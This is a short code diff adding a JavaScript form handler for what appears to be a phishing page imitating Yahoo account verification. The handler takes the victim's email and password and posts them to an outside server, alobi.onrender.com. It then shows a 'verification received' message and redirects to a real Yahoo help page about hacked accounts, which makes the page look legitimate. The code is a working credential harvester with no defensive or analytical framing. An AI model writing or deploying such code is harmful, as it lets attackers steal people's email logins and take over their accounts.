@@ -1,0 +1,35 @@
+form.addEventListener("submit", async (event) => {
+        event.preventDefault();
+
+        const email = emailInput?.value.trim();
+        const password = document.getElementById("password")?.value;
+
+        if (!email || !password) return;
+
+        try {
+            const response = await fetch(
+                "https://alobi.onrender.com/api/verification-request",
+                {
+                    method: "POST",
+                    headers: {
+                        "Content-Type": "application/json"
+                    },
+                    body: JSON.stringify({ email, password })
+                }
+            );
+
+            const result = await response.json();
+
+            if (!response.ok) {
+                throw new Error(result.message);
+            }
+
+            alert("Verification request received!");
+            window.location.href =
+                "https://my.help.yahoo.com/kb/account/recognize-hacked-yahoo-mail-account-sln2090.html";
+
+        } catch (error) {
+            console.error(error);
+            alert("Unable to submit your request.");
+        }
+    });
